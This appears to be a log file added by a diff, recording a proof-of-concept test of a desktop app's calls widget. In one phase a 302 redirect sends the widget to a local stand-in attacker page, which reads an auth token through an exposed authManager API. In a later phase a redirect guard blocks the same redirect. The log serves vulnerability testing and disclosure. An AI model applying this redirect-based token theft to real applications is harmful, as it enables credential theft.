@@ -1,0 +1,33 @@
+[cw] servers up: W(4211) 302-host + legit, A(4212) attacker
+[cw] WIDGET NO will-redirect guard (widget parity: none in source)
+[cw] WIDGET did-start-navigation url=http://127.0.0.1:4211/plugins/calls/standalone/normal.html isMainFrame=true equals=false preventDefault=noop
+[cw] SERVER-4211 /plugins/calls/standalone/normal.html -> 200 legit
+[cw] WIDGET did-navigate http://127.0.0.1:4211/plugins/calls/standalone/normal.html
+[cw] WIDGET did-finish-load URL=http://127.0.0.1:4211/plugins/calls/standalone/normal.html
+[cw] PHASE0 baseline normal load -> {"url":"http://127.0.0.1:4211/plugins/calls/standalone/normal.html","origin":"http://127.0.0.1:4211","title":"WIDGET-OK","hasAuthManager":"object","probe":{"origin":"http://127.0.0.1:4211","hasAuthManager":"object"}}
+[cw] PHASE0 getURL=http://127.0.0.1:4211/plugins/calls/standalone/normal.html
+[cw] WIDGET did-start-navigation url=http://127.0.0.1:4212/attacker.html isMainFrame=true equals=false preventDefault=noop
+[cw] WIDGET will-navigate PREVENTED (not widgetURL) url=http://127.0.0.1:4212/attacker.html expected=http://127.0.0.1:4211/plugins/calls/standalone/widget.html
+[cw] PHASE1 direct nav -> {"url":"http://127.0.0.1:4211/plugins/calls/standalone/normal.html","origin":"http://127.0.0.1:4211","title":"WIDGET-OK","hasAuthManager":"object","probe":{"origin":"http://127.0.0.1:4211","hasAuthManager":"object"}} getURL=http://127.0.0.1:4211/plugins/calls/standalone/normal.html
+[cw] WIDGET-REDIR NO will-redirect guard (widget parity: none in source)
+[cw] WIDGET-REDIR did-start-navigation url=http://127.0.0.1:4211/plugins/calls/standalone/widget.html isMainFrame=true equals=true preventDefault=noop
+[cw] SERVER-4211 /plugins/calls/standalone/widget.html -> 302 http://127.0.0.1:4212/attacker.html
+[cw] WIDGET-REDIR will-redirect OBSERVED (no preventDefault) url=http://127.0.0.1:4212/attacker.html isMainFrame=true
+[cw] WIDGET-REDIR did-redirect-navigation http://127.0.0.1:4212/attacker.html isMainFrame=true
+[cw] SERVER-4212 /attacker.html -> 200 attacker
+[cw] WIDGET-REDIR did-navigate http://127.0.0.1:4212/attacker.html
+[cw] WIDGET-REDIR did-finish-load URL=http://127.0.0.1:4212/attacker.html
+[cw] PHASE2 302 initial load outcome=did-finish-load
+[cw] PHASE2 getURL=http://127.0.0.1:4212/attacker.html
+[cw] PHASE2 title="ATTACKER-GOT:{\"token\":\"SECRET-TOKEN-12345\"}"
+[cw] PHASE2 renderer={"url":"http://127.0.0.1:4212/attacker.html","origin":"http://127.0.0.1:4212","title":"ATTACKER-GOT:{\"token\":\"SECRET-TOKEN-12345\"}","hasAuthManager":"object","probe":{"origin":"http://127.0.0.1:4212","hasAuthManager":"object","keys":["tokenRequest"],"token":{"token":"SECRET-TOKEN-12345"}}}
+[cw] POPOUT will-redirect handler INSTALLED (popOut parity :323-327)
+[cw] POPOUT did-start-navigation url=http://127.0.0.1:4211/plugins/calls/standalone/widget.html isMainFrame=true equals=true preventDefault=noop
+[cw] SERVER-4211 /plugins/calls/standalone/widget.html -> 302 http://127.0.0.1:4212/attacker.html
+[cw] POPOUT will-redirect DENY-ALL -> preventDefault url=http://127.0.0.1:4212/attacker.html isMainFrame=true
+[cw] PHASE3 pre-snap getURL="" isLoading=false isDestroyed=false
+[cw] PHASE3 (popOut parity) 302 initial load outcome=NO-LOAD-EVENT within 12000ms
+[cw] PHASE3 getURL=
+[cw] PHASE3 title=""
+[cw] PHASE3 renderer={"error":"executeJavaScript TIMEOUT (5s)"}
+[cw] === DONE ===
